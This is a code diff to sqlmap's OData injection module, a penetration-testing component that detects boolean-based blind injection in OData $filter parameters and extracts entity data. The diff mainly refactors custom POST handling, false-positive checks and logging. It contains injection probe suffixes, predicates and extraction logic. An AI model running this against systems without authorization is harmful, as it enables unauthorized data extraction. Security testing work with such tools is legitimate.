@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -25,7 +25,6 @@ value the application cannot produce by itself.
 """
 
 import re
-import time
 
 from collections import namedtuple
 
@@ -37,11 +36,19 @@ from lib.core.data import conf
 from lib.core.data import logger
 from lib.core.enums import CUSTOM_LOGGING
 from lib.core.enums import PLACE
-from lib.utils.nonsql import InconclusiveError
-from lib.utils.nonsql import resolveBit
-from lib.utils.nonsql import sqlErrorPresent
 from lib.utils.nonsql import blockedStatus
+from lib.utils.nonsql import customPostOriginalValue
+from lib.utils.nonsql import customPostPayload
+from lib.utils.nonsql import evaluated
+from lib.utils.nonsql import InconclusiveError
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFinding
+from lib.utils.nonsql import reportRecords
+from lib.utils.nonsql import resolveBit
+from lib.utils.nonsql import skipParameter
+from lib.utils.nonsql import sqlErrorPresent
+from lib.utils.nonsql import stripReflection
+from lib.utils.nonsql import twinOperands
 from lib.utils.nonsql import userDecision
 from lib.utils.nonsql import userOracleActive
 from lib.core.settings import HUFFMAN_PRIOR_WEIGHTS
@@ -59,7 +66,7 @@ from lib.core.settings import SQLMAP_ENVIRONMENT_PREFIX
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
 from lib.utils.xrange import xrange
-from thirdparty.six.moves.urllib.parse import quote as _quote
+from lib.utils.nonsql import quote as _quote
 
 
 SENTINEL = randomStr(length=10, lowercase=True)
@@ -124,7 +131,7 @@ def _literal(ordinal):
 
 
 def _delim(place):
-    return conf.paramDel or (';' if place == PLACE.COOKIE else '&')
+    return (conf.cookieDel or ';') if place == PLACE.COOKIE else (conf.paramDel or '&')
 
 
 def _confParameters(place):
@@ -132,6 +139,8 @@ def _confParameters(place):
 
 
 def _originalValue(place, parameter):
+    if place == PLACE.CUSTOM_POST:
+        return customPostOriginalValue(place, parameter)
     # decoded on the way in, re-encoded by _send() on the way out, so the module works in plain text
     # and a value carrying %XX/'+' round-trips to exactly what the application originally received
     for pair in _confParameters(place).split(_delim(place)):
@@ -164,23 +173,28 @@ def _send(place, parameter, value, raw=False):
     emits both as data, and unencoded the '&' probe returned a 400 whose InconclusiveError aborted the
     WHOLE property, so any value holding one of them dumped as '?'."""
 
-    if conf.delay:
-        time.sleep(conf.delay)
-
     saved = conf.parameters.get(place, "")
-    conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
+    kwargs = {}
+    if place == PLACE.CUSTOM_POST:
+        payload = customPostPayload(place, parameter, value)
+        if payload is None:
+            return None
+        kwargs["post"] = payload
+    else:
+        conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
     try:
         if conf.verbose >= 3:
             logger.log(CUSTOM_LOGGING.PAYLOAD, "%s=%s" % (parameter, value))
-        page, _, code = Request.getPage(raise404=False, silent=True)
+        page, _, code = Request.getPage(raise404=False, silent=True, **kwargs)
         if not raw and (blockedStatus(code) or (code and code >= 400)):
             return None
-        return page or ""
+        return stripReflection(page, value) or ""
     except Exception as ex:
         logger.debug("OData probe request failed: %s" % getUnicode(ex))
         return None
     finally:
-        conf.parameters[place] = saved
+        if place != PLACE.CUSTOM_POST:
+            conf.parameters[place] = saved
 
 
 def _isError(page):
@@ -201,9 +215,11 @@ def _probeError(place, parameter):
 
     original = _originalValue(place, parameter) or "1"
     normal = _send(place, parameter, original, raw=True)
+    if normal is None:
+        return None, None
     for suffix in ("'", '"', ")", " eq "):
         broken = _send(place, parameter, original + suffix, raw=True)
-        if not broken or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
+        if broken is None or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
             continue
         backend = _backendFromError(broken)
         if backend and not _isError(normal):
@@ -215,12 +231,14 @@ def _boolean(truthy, falsy):
     truePage = truthy()
     if truePage is None or _isError(truePage):
         return None
-    if _ratio(truePage, truthy()) < UPPER_RATIO_BOUND:
+    truePage2 = truthy()
+    if truePage2 is None or _isError(truePage2) or _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
         return None
     falsePage = falsy()
     if falsePage is None or _isError(falsePage):
         return None
-    if _ratio(falsePage, falsy()) < UPPER_RATIO_BOUND:
+    falsePage2 = falsy()
+    if falsePage2 is None or _isError(falsePage2) or _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
         return None
     if userOracleActive():
         return truePage if (userDecision(truePage) is True and userDecision(falsePage) is False) else None
@@ -229,14 +247,25 @@ def _boolean(truthy, falsy):
     return None
 
 
+def _evaluated(place, parameter, template, falsePayload, wrap):
+    """Requires that a further (textually different) comparison acts the same"""
+
+    def twin():
+        first, second = twinOperands()
+        return _send(place, parameter, wrap("%s gt %s" % (first, second))), _send(place, parameter, wrap("%s gt %s" % (second, first)))
+
+    return evaluated(template, _send(place, parameter, falsePayload) or "", twin, _isError)
+
+
 def _detectBoolean(place, parameter):
     for trueBreak, falseBreak, prefix, suffix in _BOUNDARY_TABLE:
         truePayload = SENTINEL + trueBreak
         falsePayload = SENTINEL + falseBreak
         template = _boolean(lambda p=truePayload: _send(place, parameter, p),
                             lambda p=falsePayload: _send(place, parameter, p))
-        if template:
-            return template, truePayload, Boundary(prefix, suffix)
+        boundary = Boundary(prefix, suffix)
+        if template is not None and _evaluated(place, parameter, template, falsePayload, lambda _: _wrap(boundary, _)):
+            return template, truePayload, boundary
     return None, None, None
 
 
@@ -256,7 +285,7 @@ _ODATA_PREDICATES = (
 def _confirmOData(place, parameter, boundary):
     for truePred, falsePred in _ODATA_PREDICATES:
         if _boolean(lambda p=_wrap(boundary, truePred): _send(place, parameter, p),
-                    lambda p=_wrap(boundary, falsePred): _send(place, parameter, p)):
+                    lambda p=_wrap(boundary, falsePred): _send(place, parameter, p)) is not None:
             return True
     return False
 
@@ -302,9 +331,11 @@ def _makeOracle(place, parameter, boundary, truePredicate="(1 eq 1)"):
 
     if trueTemplate is None or falseTemplate is None or _isError(trueTemplate) or _isError(falseTemplate):
         return None
-    if _ratio(trueTemplate, _send(place, parameter, truePayload)) < UPPER_RATIO_BOUND:
+    trueAgain = _send(place, parameter, truePayload)
+    if trueAgain is None or _isError(trueAgain) or _ratio(trueTemplate, trueAgain) < UPPER_RATIO_BOUND:
         return None
-    if _ratio(falseTemplate, _send(place, parameter, falsePayload)) < UPPER_RATIO_BOUND:
+    falseAgain = _send(place, parameter, falsePayload)
+    if falseAgain is None or _isError(falseAgain) or _ratio(falseTemplate, falseAgain) < UPPER_RATIO_BOUND:
         return None
     if _ratio(trueTemplate, falseTemplate) >= UPPER_RATIO_BOUND:
         return None
@@ -418,8 +449,8 @@ def _findKeyAndEntities(place, parameter, boundary, emptyPage, errorSurface=True
                 misses += 1
         if present:
             if len(present) >= ODATA_MAX_RECORDS:
-                logger.warning("stopped at the %d-entity cap, so further entities are left undumped "
-                               "(raise it with %s_ODATA_MAX_RECORDS)" % (ODATA_MAX_RECORDS, SQLMAP_ENVIRONMENT_PREFIX))
+                logger.warning("reached the limit of %d entities, so the remaining ones are not dumped "
+                               "(raise it with environment variable '%s_ODATA_MAX_RECORDS')" % (ODATA_MAX_RECORDS, SQLMAP_ENVIRONMENT_PREFIX))
             return candidate, present
     return None, []
 
@@ -470,8 +501,8 @@ def _inferField(oracle, key, keyValue, field, maxLen=ODATA_MAX_LENGTH, useIn=Non
         if length >= maxLen:
             # the bisection is bounded, so a value at the bound is a FLOOR, not a measurement - saying
             # nothing here hands back a prefix that reads exactly like a complete value
-            logger.warning("property '%s' is at least %d characters; the recovered value is truncated "
-                           "at the cap (raise it with %s_ODATA_MAX_LENGTH)" % (field, maxLen, SQLMAP_ENVIRONMENT_PREFIX))
+            logger.warning("property '%s' is at least %d characters long, so the recovered value is truncated "
+                           "(raise the limit with environment variable '%s_ODATA_MAX_LENGTH')" % (field, maxLen, SQLMAP_ENVIRONMENT_PREFIX))
 
         chars = []
         for pos in xrange(length):
@@ -493,27 +524,9 @@ def _inferField(oracle, key, keyValue, field, maxLen=ODATA_MAX_LENGTH, useIn=Non
                 break
             chars.append(recovered)
     except InconclusiveError:
-        logger.warning("OData extraction aborted for '%s' (oracle inconclusive after retries)" % field)
+        logger.warning("OData extraction aborted for '%s' (responses still inconclusive after retries)" % field)
         return None
     return "".join(chars)
-
-
-def _grid(columns, rows):
-    columns = [getUnicode(_) for _ in columns]
-    rows = [[getUnicode(_) for _ in row] for row in rows]
-    widths = []
-    for index, column in enumerate(columns):
-        width = len(column)
-        for row in rows:
-            if index < len(row):
-                width = max(width, len(getUnicode(row[index])))
-        widths.append(width)
-    separator = "+-" + "-+-".join("-" * _ for _ in widths) + "-+"
-
-    def line(cells):
-        return "| " + " | ".join((getUnicode(cells[index]) if index < len(cells) else "").ljust(widths[index]) for index in xrange(len(columns))) + " |"
-
-    return "\n".join([separator, line(columns), separator] + [line(row) for row in rows] + [separator])
 
 
 def _dumpEntities(place, parameter, boundary, emptyPage):
@@ -524,12 +537,12 @@ def _dumpEntities(place, parameter, boundary, emptyPage):
 
     errorSurface = _hasErrorSurface(place, parameter, boundary)
     if not errorSurface:
-        logger.debug("this endpoint swallows the service's $filter errors, so property existence is "
-                     "decided through the boolean oracle instead of an error/no-error split")
+        logger.debug("this endpoint suppresses '$filter' errors, so property existence is "
+                     "checked through boolean-based inference instead")
 
     key, keys = _findKeyAndEntities(place, parameter, boundary, emptyPage, errorSurface)
     if not key:
-        logger.info("no numeric key property found among %s; reporting detection only"
+        logger.info("no numeric key property found among %s, reporting detection only"
                     % ", ".join(ODATA_KEY_CANDIDATES[:4]))
         return
 
@@ -538,13 +551,13 @@ def _dumpEntities(place, parameter, boundary, emptyPage):
     else:
         probe = _makeOracle(place, parameter, boundary, truePredicate="(%s eq %d)" % (key, keys[0]))
         if probe is None:
-            logger.info("property enumeration needs a per-entity oracle this endpoint does not support; "
+            logger.info("this endpoint does not support the per-entity inference needed for property enumeration, "
                         "reporting detection only")
             return
         reachable = [_ for _ in ODATA_COMMON_FIELDS if _ != key and _fieldExistsBlind(probe, key, keys[0], _)]
 
     fields = [key] + reachable
-    logger.info("key property '%s'; %d entit%s; reachable properties: %s"
+    logger.info("key property '%s' (%d entit%s), reachable properties: %s"
                 % (key, len(keys), "y" if len(keys) == 1 else "ies", ", ".join(fields)))
 
     rows = []
@@ -557,7 +570,7 @@ def _dumpEntities(place, parameter, boundary, emptyPage):
             # a property of the service, not of the entity, so it is settled once for the whole dump
             useIn = _supportsIn(oracle, "%s eq %d and " % (key, value))
             logger.debug("service %s the 'in' operator, so one probe covers %d candidate character(s)"
-                         % ("speaks" if useIn else "does not speak", len(_CS_ORDS) if useIn else ODATA_CHARSET_BLOCK))
+                         % ("supports" if useIn else "does not support", len(_CS_ORDS) if useIn else ODATA_CHARSET_BLOCK))
         row = [str(value)]
         for field in fields[1:]:
             recovered = _inferField(oracle, key, value, field, useIn=useIn)
@@ -565,8 +578,7 @@ def _dumpEntities(place, parameter, boundary, emptyPage):
         rows.append(row)
 
     if rows:
-        conf.dumper.singleString("OData: entities dumped through '$filter' (%d)\n%s"
-                                 % (len(rows), _grid(fields, rows)))
+        reportRecords("OData: entities dumped through '$filter' (%d)" % len(rows), "Entities", fields, rows)
 
 
 def odataScan():
@@ -579,14 +591,14 @@ def odataScan():
     logger.debug(debugMsg)
 
     if not conf.paramDict:
-        logger.error("no request parameters to test (use --data, GET params, or similar)")
+        logger.error("no parameter(s) found for testing (e.g. provide GET parameters or option '--data')")
         return
 
     tested = found = 0
 
     for place in (_ for _ in ODATA_PLACES if _ in conf.paramDict):
         for parameter in list(conf.paramDict[place].keys()):
-            if conf.testParameter and parameter not in conf.testParameter:
+            if skipParameter(place, parameter):
                 continue
 
             tested += 1
@@ -597,13 +609,13 @@ def odataScan():
                 logger.info("%s parameter '%s' reaches an OData service (framework: '%s')" % (place, parameter, backendHint))
 
             template, payload, boundary = _detectBoolean(place, parameter)
-            if not template:
+            if template is None:
                 continue
 
             isOData = _confirmOData(place, parameter, boundary) or bool(backendHint)
             if not isOData:
-                logger.info("%s parameter '%s' shows a boolean differential but no OData-only construct "
-                            "confirmed it; not attributing to OData (may be plain SQL injection)"
+                logger.info("%s parameter '%s' appears to be injectable, but not specifically through OData "
+                            "(probably SQL injection). Rerun without switch '--odata'"
                             % (place, parameter))
                 continue
 
@@ -617,12 +629,10 @@ def odataScan():
             versionMsg = " %s" % version if version else ""
             logger.info("%s parameter '%s' is vulnerable to OData injection (framework: '%s'%s)"
                         % (place, parameter, backend, versionMsg))
-            conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: OData injection\n"
-                                     "    Title: OData $filter boolean-based blind\n    Payload: %s=%s\n---"
-                                     % (parameter, place, parameter, payload))
+            reportFinding(parameter, place, "OData injection", "OData $filter boolean-based blind", payload, "%s%s" % (backend, versionMsg))
 
             if detectOracle is None:
-                logger.info("extraction disabled (true/false models not reliably separable); detection stands")
+                logger.info("data extraction disabled (true and false responses are not reliably distinguishable)")
                 continue
 
             emptyPage = _send(place, parameter, _wrap(boundary, "(1 eq 2)"))
